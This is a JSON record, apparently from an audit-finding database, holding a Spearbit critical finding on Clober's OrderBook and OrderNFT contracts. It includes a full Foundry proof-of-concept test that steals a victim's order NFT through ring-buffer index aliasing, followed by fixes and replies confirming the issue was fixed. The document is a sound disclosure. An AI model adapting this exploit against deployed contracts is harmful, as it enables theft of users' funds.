@@ -1,0 +1,119 @@
+{
+  "assignment": {
+    "category": "business_logic",
+    "modes": [
+      "content"
+    ],
+    "rule_ids": [
+      "business_logic.incorrect_state_transition"
+    ],
+    "subcategory": "incorrect_state_transition"
+  },
+  "finding": {
+    "auditfirm_id": "6",
+    "auditfirms_auditfirm": {
+      "logo_square": "spearbit_square.png",
+      "name": "Spearbit"
+    },
+    "bookmarked": false,
+    "content": "## Severity: Critical Risk\n\n## Context\n- `OrderBook.sol#L410`\n- `OrderNFT.sol#L285`\n\n## Description\nThe order queue is implemented as a ring buffer. To retrieve an order (`Orderbook.getOrder`), the index in the queue is computed as `orderIndex % _MAX_ORDER`. The owner of an `OrderNFT` also uses this function.\n\n```solidity\nfunction _getOrder(OrderKey calldata orderKey) internal view returns (Order storage) {\n    return _getQueue(orderKey.isBid, orderKey.priceIndex).orders[orderKey.orderIndex & _MAX_ORDER_M];\n}\n```\n\n`CloberOrderBook(market).getOrder(decodeId(tokenId)).owner`\n\nAs a result, the current owner of the NFT of `orderIndex` also owns all NFTs with `orderIndex + k * _MAX_ORDER`.\n\nAn attacker can set approvals of future token IDs to themselves. These approvals are not cleared on `OrderNFT.onMint`. When a victim mints this future token ID, the attacker can steal the NFT and cancel the NFT to claim their tokens.\n\n```solidity\n// SPDX-License-Identifier: BUSL-1.1\npragma solidity ^0.8.0;\n\nimport \"forge-std/Test.sol\";\nimport \"../../../../contracts/interfaces/CloberMarketSwapCallbackReceiver.sol\";\nimport \"../../../../contracts/mocks/MockQuoteToken.sol\";\nimport \"../../../../contracts/mocks/MockBaseToken.sol\";\nimport \"../../../../contracts/mocks/MockOrderBook.sol\";\nimport \"../../../../contracts/markets/VolatileMarket.sol\";\nimport \"../../../../contracts/OrderNFT.sol\";\nimport \"../utils/MockingFactoryTest.sol\";\nimport \"./Constants.sol\";\n\ncontract ExploitsTest is Test, CloberMarketSwapCallbackReceiver, MockingFactoryTest {\n    struct Return {\n        address tokenIn;\n        address tokenOut;\n        uint256 amountIn;\n        uint256 amountOut;\n        uint256 refundBounty;\n    }\n    \n    struct Vars {\n        uint256 inputAmount;\n        uint256 outputAmount;\n        uint256 beforePayerQuoteBalance;\n        uint256 beforePayerBaseBalance;\n        uint256 beforeTakerQuoteBalance;\n        uint256 beforeOrderBookEthBalance;\n    }\n\n    MockQuoteToken quoteToken;\n    MockBaseToken baseToken;\n    MockOrderBook orderBook;\n    OrderNFT orderToken;\n\n    function setUp() public {\n        quoteToken = new MockQuoteToken();\n        baseToken = new MockBaseToken();\n    }\n\n    function cloberMarketSwapCallback(\n        address tokenIn,\n        address tokenOut,\n        uint256 amountIn,\n        uint256 amountOut,\n        bytes calldata data\n    ) external payable {\n        if (data.length != 0) {\n            Return memory expectedReturn = abi.decode(data, (Return));\n            assertEq(tokenIn, expectedReturn.tokenIn, \"ERROR_TOKEN_IN\");\n            assertEq(tokenOut, expectedReturn.tokenOut, \"ERROR_TOKEN_OUT\");\n            assertEq(amountIn, expectedReturn.amountIn, \"ERROR_AMOUNT_IN\");\n            assertEq(amountOut, expectedReturn.amountOut, \"ERROR_AMOUNT_OUT\");\n            assertEq(msg.value, expectedReturn.refundBounty, \"ERROR_REFUND_BOUNTY\");\n        }\n        IERC20(tokenIn).transfer(msg.sender, amountIn);\n    }\n\n    function _createOrderBook(int24 makerFee, uint24 takerFee) private {\n        orderToken = new OrderNFT();\n        orderBook = new MockOrderBook(\n            address(orderToken),\n            address(quoteToken),\n            address(baseToken),\n            1,\n            10**4,\n            makerFee,\n            takerFee,\n            address(this)\n        );\n        orderToken.init(\"\", \"\", address(orderBook), address(this));\n        uint256 _quotePrecision = 10**quoteToken.decimals();\n        quoteToken.mint(address(this), 1000000000 * _quotePrecision);\n        quoteToken.approve(address(orderBook), type(uint256).max);\n        uint256 _basePrecision = 10**baseToken.decimals();\n        baseToken.mint(address(this), 1000000000 * _basePrecision);\n        baseToken.approve(address(orderBook), type(uint256).max);\n    }\n\n    function _buildLimitOrderOptions(bool isBid, bool postOnly) private pure returns (uint8) {\n        return (isBid ? 1 : 0) + (postOnly ? 2 : 0);\n    }\n\n    uint256 private constant _MAX_ORDER = 2**15; // 32768\n    uint256 private constant _MAX_ORDER_M = 2**15 - 1; // % 32768\n\n    function testExploit2() public {\n        _createOrderBook(0, 0);\n        address attacker = address(0x1337);\n        address attacker2 = address(0x1338);\n        address victim = address(0xbabe);\n\n        // Step 1. Attacker creates an ASK limit order and receives NFT\n        uint16 priceIndex = 100;\n        uint256 orderIndex = orderBook.limitOrder{value: Constants.CLAIM_BOUNTY * 1 gwei}({\n            user: attacker,\n            priceIndex: priceIndex,\n            rawAmount: 0,\n            baseAmount: 1e18,\n            options: _buildLimitOrderOptions(Constants.ASK, Constants.POST_ONLY),\n            data: new bytes(0)\n        });\n\n        // Step 2. Given the `OrderKey` which represents the created limit order, an attacker can craft ambiguous tokenIds\n        CloberOrderBook.OrderKey memory orderKey = CloberOrderBook.OrderKey({isBid: false, priceIndex: priceIndex, orderIndex: orderIndex});\n        uint256 currentTokenId = orderToken.encodeId(orderKey);\n        orderKey.orderIndex += _MAX_ORDER;\n        uint256 futureTokenId = orderToken.encodeId(orderKey);\n\n        // Step 3. Attacker approves the futureTokenId to themselves, and cancels the current id\n        vm.startPrank(attacker);\n        orderToken.approve(attacker2, futureTokenId);\n        CloberOrderBook.OrderKey[] memory orderKeys = new CloberOrderBook.OrderKey[](1);\n        orderKeys[0] = orderKey;\n        orderKeys[0].orderIndex = orderIndex; // restore original orderIndex\n        orderBook.cancel(attacker, orderKeys);\n        vm.stopPrank();\n\n        // Step 4. Attacker fills queue, victim creates their order recycles orderIndex 0\n        uint256 victimOrderSize = 1e18;\n        for (uint256 i = 0; i < _MAX_ORDER; i++) {\n            orderBook.limitOrder{value: Constants.CLAIM_BOUNTY * 1 gwei}({\n                user: i < _MAX_ORDER - 1 ? attacker : victim,\n                priceIndex: priceIndex,\n                rawAmount: 0,\n                baseAmount: victimOrderSize,\n                options: _buildLimitOrderOptions(Constants.ASK, Constants.POST_ONLY),\n                data: new bytes(0)\n            });\n        }\n\n        assertEq(orderToken.ownerOf(futureTokenId), victim);\n\n        // Step 5. Attacker steals the NFT and can cancel to receive the tokens\n        vm.startPrank(attacker2);\n        orderToken.transferFrom(victim, attacker, futureTokenId);\n        vm.stopPrank();\n\n        assertEq(orderToken.ownerOf(futureTokenId), attacker);\n        uint256 baseBalanceBefore = baseToken.balanceOf(attacker);\n        vm.startPrank(attacker);\n        orderKeys[0].orderIndex = orderIndex + _MAX_ORDER;\n        orderBook.cancel(attacker, orderKeys);\n        vm.stopPrank();\n\n        assertEq(baseToken.balanceOf(attacker) - baseBalanceBefore, victimOrderSize);\n    }\n}\n\n## Recommendation\nThe approvals should be cleared on `onMint`, similar to `onBurn`. The owner must not control any future or past, already burned, tokens that map to the same index mod `_MAX_ORDER`. This must be fully prevented to mitigate this attack. Revert in `getOrder` if the `orderKey` maps to an NFT that has already been burned or has not been minted yet. See \"Order owner isn't zeroed after burning\" recommendation to correctly detect burned tokens.\n\n```solidity\nfunction onMint(\n    address to,\n    bool isBid,\n    uint16 priceIndex,\n    uint256 orderIndex\n) external onlyOrderBook {\n    require(to != address(0), Errors.EMPTY_INPUT);\n    uint256 tokenId = _encodeId(isBid, priceIndex, orderIndex);\n    // Clear approvals\n    _approve(to, address(0), tokenId);\n    _increaseBalance(to);\n    emit Transfer(address(0), to, tokenId);\n}\n```\n\n```solidity\nfunction _getOrder(OrderKey calldata orderKey) internal view returns (Order storage) {\n    uint256 currentIndex = _getQueue(orderKey.isBid, orderKey.priceIndex).index;\n    // valid active tokens are [currentIndex - _MAX_ORDER, currentIndex)\n    require(orderKey.orderIndex < currentIndex, Errors.NFT_INVALID_ID);\n    if (currentIndex >= _MAX_ORDER) {\n        require(orderKey.orderIndex >= currentIndex - _MAX_ORDER, Errors.NFT_INVALID_ID);\n    }\n    return _getQueue(orderKey.isBid, orderKey.priceIndex).orders[orderKey.orderIndex & _MAX_ORDER_M];\n}\n```\n\n**Clober:** Due to this issue, I think it would be better to implement the `orderIndex` validation logic suggested by you in the `_getOrder` function, to all external functions that receive `orderIndex`/`orderKey`. Fixed in PR 352.\n\n**Spearbit:** Fixed. The approval reset is not done in `onMint`, but as discussed, it shouldn't be needed if nobody can control unminted tokens. Furthermore, the fix to `OrderBook Denial of Service` leveraging blacklistable tokens like USDC ensures that each order index is now unique.",
+    "contest_id": "",
+    "contest_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/Clober-Spearbit-Security-Review.pdf",
+    "contest_prize_txt": "",
+    "finders_count": 5,
+    "firm_logo_square": "spearbit_square.png",
+    "firm_name": "Spearbit",
+    "general_score": 5,
+    "github_link": "",
+    "id": "7254",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "Desmond Ho"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Grmpyninja"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Christoph Michel"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Throttle"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Taek Lee"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Ownership"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Don't update state"
+        }
+      }
+    ],
+    "kind": "PDF",
+    "pdf_link": "https://solodit-bucket.s3.amazonaws.com/storage/reports/spearbit/Clober-Spearbit-Security-Review.pdf",
+    "pdf_page_from": 8,
+    "protocol_id": "39",
+    "protocol_name": "CLOBER",
+    "protocols_protocol": {
+      "name": "CLOBER",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Bridge"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Yield"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Cross Chain"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Staking Pool"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "ordernft-theft-due-to-controlling-future-and-past-tokens-of-same-order-index-spearbit-clober-pdf",
+    "source_link": "https://github.com/spearbit/portfolio/blob/master/pdfs/Clober-Spearbit-Security-Review.pdf",
+    "sponsor_link": "",
+    "sponsor_name": "",
+    "summary": "\nThis bug report is regarding the OrderBook and OrderNFT contracts. The order queue is implemented as a ring buffer, and the owner of an OrderNFT also uses this function. An attacker can set approvals of future token IDs to themself, allowing them to steal the NFT and cancel the NFT to claim the tokens. To prevent this attack, the approvals should be cleared on onMint, similar to onBurn. The owner must not control any future or past, already burned, tokens that map to the same index mod _MAX_ORDER. This must be fully prevented to mitigate this attack. The getOrder function should also revert if the orderKey maps to an NFT that has already been burned or not been minted yet. Furthermore, the fix to OrderBook Denial of Service leveraging blacklistable tokens like USDC ensures that each order index is now unique.",
+    "title": "OrderNFT theft due to controlling future and past tokens of same order index"
+  }
+}
